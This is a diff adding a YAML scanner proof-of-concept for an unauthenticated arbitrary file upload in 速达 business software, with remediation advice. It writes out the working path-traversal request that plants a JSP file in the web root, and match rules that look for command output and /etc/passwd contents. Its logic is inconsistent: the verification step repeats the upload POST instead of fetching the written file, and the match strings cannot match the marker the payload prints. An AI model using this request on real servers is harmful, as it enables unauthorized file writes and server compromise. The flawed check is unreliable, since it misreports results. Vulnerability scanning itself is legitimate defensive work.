@@ -1,0 +1,84 @@
+Id:
+VulnIde: 'vuln-Tss-0182-2'
+Name: '速达软件全系产品任意文件上传漏洞'
+CVEId: ''
+PrivilegeVuln: 0
+Enabled: true
+Level: medium
+RequestConfigs:
+  - Method: POST
+    Url: '/report/DesignReportSave.jsp?report=../dudesuite.jsp'
+    Headers: |-
+      Content-Type: application/octet-stream
+    PostData: |-
+      <% out.print("dudesuite");%>
+    Remark: '第一步：把脚本/文件写进 Web 目录（写请求，语料原文）'
+  - Method: POST
+    Url: '/report/DesignReportSave.jsp?report=../dudesuite.jsp'
+    Headers: |-
+      Content-Type: application/octet-stream
+    Remark: '第二步：访问刚写入的文件，检查脚本是否真的生效（判定只看这一步的响应）'
+MatchRules:
+  - MatchType: text
+    ResponseIndex: 1
+    Target: body
+    Condition: contains_any
+    Content: |-
+      uid=
+      gid=
+      root:x:0:0
+      www-data
+      nobody:
+      PHP Version
+      php.ini
+      allow_url_fopen
+      nt authority
+      volume serial number
+TestDepth: single-domain
+Verification: unverified
+Confidence: 70
+Author: TestSecScan
+CweId: 'CWE-434'
+CvssScore: '9.8'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】# 速达软件全系产品任意文件上传漏洞
+
+  更新时间：2023-12-11
+
+  漏洞编号：
+
+  漏洞说明：速达软件全系产品存在任意文件上传漏洞，未经身份认证得攻击者可以通过此漏洞上传恶意后门文件，执行任意指令，造成服务器失陷。影响版本：速达A3.cloud BAS、速达A3.cloud STD、速达A30.cloud PRO、速达3000.online PRO、速达A4.cloud BAS、速达A4.cloud STD、速达A40.cloud PRO、速达4000.online PRO、速达A5.cloud STD、速达A50.cloud PRO、速达A70.cloud PRO、速达5000.online PRO、速达7000.online PRO
+
+  漏洞特征：app="速达软件-公司产品"
+
+  验证脚本：HTTP
+
+
+  POST /report/DesignReportSave.jsp?report=../dudesuite.jsp HTTP/1.1
+  Accept-Encoding: gzip, deflate
+  Accept: text/html,application/xhtml+xml,application/xml;q=0.9,image/avif,image/webp,*/*;q=0.8
+  Connection: close
+  Accept-Language: zh-CN,zh;q=0.8,zh-TW;q=0.7,zh-HK;q=0.5,en-US;q=0.3,en;q=0.2
+  Upgrade-Insecure-Requests: 1
+  Content-Type: application/octet-stream
+
+  响应代码特征：200
+
+  响应内容特征：
+
+  上传文件定位：/dudesuite.jsp
+
+  验证文件来源：公众号：渗透安全HackTwo
+  【判定依据（两步证据）】第一步把脚本/文件写进 Web 目录（文件名 `designreportsave.jsp`、`dudesuite.jsp`），**第二步访问同一个文件**并检查响应里是否出现脚本生效/命令输出的特征（`uid=`/`gid=`/`PHP Version` 等）——只有第二步命中才说明写进去的东西真能执行，第一步返回成功并不等于可利用。
+  【副作用】会在目标上留下一个我们写入的文件（语料原文如此）；如需更保守，请把第一步的载荷换成只写一个无害标记文件。
+  【已知边界】第二步路径按语料原文；目标把上传目录设为不可解析时不命中。
+  【语料来源】xsssql（xsssql/aid-3334）
+Solution: |-
+  上传/写入接口必须鉴权，并做白名单后缀 + Content-Type 双重校验；文件重命名后存到 Web 根目录之外；禁用上传目录的脚本解析（如 Nginx `location ^~ /uploads { }` 不转发给后端）。
+AddTime: 2026-09-20T00:00:00+08:00
+References: 'https://github.com/dontian122/POC'
+PocType: yaml
+PocNum: 2
+Hash: ""
